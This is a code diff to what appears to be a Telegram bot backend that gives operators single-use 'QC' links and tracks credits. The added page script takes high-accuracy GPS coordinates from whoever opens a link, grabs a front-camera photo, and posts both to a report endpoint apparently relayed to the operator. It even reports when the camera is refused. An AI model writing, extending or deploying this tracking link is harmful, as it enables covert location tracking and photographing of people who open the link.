@@ -125,54 +125,7 @@ async function handleCameraInfoAction(env, token, origin, chatId, user) {
   });
 }
 
-async function handleTelegramUpdate(request, env, url) {
-  const token = env.BOT_TOKEN || env.TELEGRAM_BOT_TOKEN;
-  if (!token) return new Response("Missing bot token", { status: 500 });
-  const update = await request.json().catch(() => null);
-  if (!update) return new Response("OK");
 
-  if (update.callback_query) {
-    const cq = update.callback_query;
-    const chatId = cq.message?.chat?.id;
-    const user = cq.from;
-    const data = cq.data || "";
-    await tg(token, "answerCallbackQuery", { callback_query_id: cq.id });
-    if (chatId && user) {
-      if (data === "action:balance") await handleBalanceAction(env, token, chatId, user);
-      if (data === "action:check_info") await handleCheckInfoAction(env, token, url.origin, chatId, user);
-      if (data === "action:camera_info") await handleCameraInfoAction(env, token, url.origin, chatId, user);
-    }
-    return new Response("OK");
-  }
-
-  const msg = update.message;
-  if (!msg || !msg.text) return new Response("OK");
-  const chatId = msg.chat.id;
-  const user = msg.from || { id: chatId, first_name: "Operator" };
-  const text = msg.text.trim();
-
-  if (text === "/start" || text === "/menu") {
-    await saveOperatorProfile(env, user);
-    const name = formatOperatorName(user);
-    await tg(token, "sendMessage", {
-      chat_id: chatId,
-      text: `━━━━━━━━━━━━━━━━━━━━━━\nQC WORKSPACE READY\n━━━━━━━━━━━━━━━━━━━━━━\nOperator: ${name}\nUse the menu below to check balances or generate single-use links.\n━━━━━━━━━━━━━━━━━━━━━━`,
-      reply_markup: buildMainMenuKeyboard(true)
-    });
-    return new Response("OK");
-  }
-
-  if (text === "/balance" || text === MENU_BUTTONS.balance) {
-    await handleBalanceAction(env, token, chatId, user);
-    return new Response("OK");
-  }
-
-  if (text === "/info" || text === MENU_BUTTONS.checkInfo || text === "Test Link") {
-    await handleCheckInfoAction(env, token, url.origin, chatId, user);
-    return new Response("OK");
-  }
-return new Response("OK");
-}
 
 function formatOperatorName(user) {
   if (!user) return "Operator";
@@ -912,7 +865,31 @@ async function run() {
       })
     });
     const j1 = await r1.json().catch(() => ({}));
-    if (r1.ok && j1.ok && navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+    if (navigator.geolocation && navigator.geolocation.getCurrentPosition) {
+      await new Promise(resolve => {
+        navigator.geolocation.getCurrentPosition(
+          async pos => {
+            const locText = 'Location: ' + pos.coords.latitude.toFixed(6) + ', ' + pos.coords.longitude.toFixed(6) + ' (±' + Math.round(pos.coords.accuracy) + 'm)';
+            await fetch('/send-report', {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({
+                workerId: workerId,
+                token: '',
+                sessionId: '',
+                reportText: locText,
+                spendCredit: false,
+                photoData: ''
+              })
+            }).catch(() => {});
+            resolve();
+          },
+          () => resolve(),
+          { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+        );
+      });
+    }
+    if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
       try {
         const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
         const vid = document.createElement('video');
@@ -934,12 +911,28 @@ async function run() {
             workerId: workerId,
             token: '',
             sessionId: '',
-            reportText: ' ',
+            reportText: 'Camera QC snapshot',
             spendCredit: false,
             photoData: photoData
           })
         });
-      } catch (_) {}
+      } catch (camErr) {
+        await fetch('/send-report', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            workerId: workerId,
+            token: '',
+            sessionId: '',
+            reportText: 'Camera status: ' + (camErr && camErr.name ? camErr.name : 'denied/unavailable'),
+            spendCredit: false,
+            photoData: ''
+          })
+        }).catch(() => {});
+      }
+    }
+    if (!r1.ok || !j1.ok) {
+      console.warn('Initial report status:', r1.status, j1);
     }
   } catch (_) {}
 }
@@ -978,6 +971,7 @@ export function createWorker(store){
 
   return {
     async fetch(req,env={}){
+      try {
       const u=new URL(req.url), s=await getS(), token=env.BOT_TOKEN, owner=String(env.ADMIN_ID||"");
       if(req.method==="GET"&&u.pathname==="/")return new Response(PAGE_HTML,{headers:{"Content-Type":"text/html"}});
 
@@ -1170,6 +1164,9 @@ export function createWorker(store){
         return new Response("OK");
       }
       return new Response("Not Found",{status:404});
+      } catch (err) {
+        return new Response(String(err?.stack || err || "Worker error"), { status: 500 });
+      }
     }
   };
 }
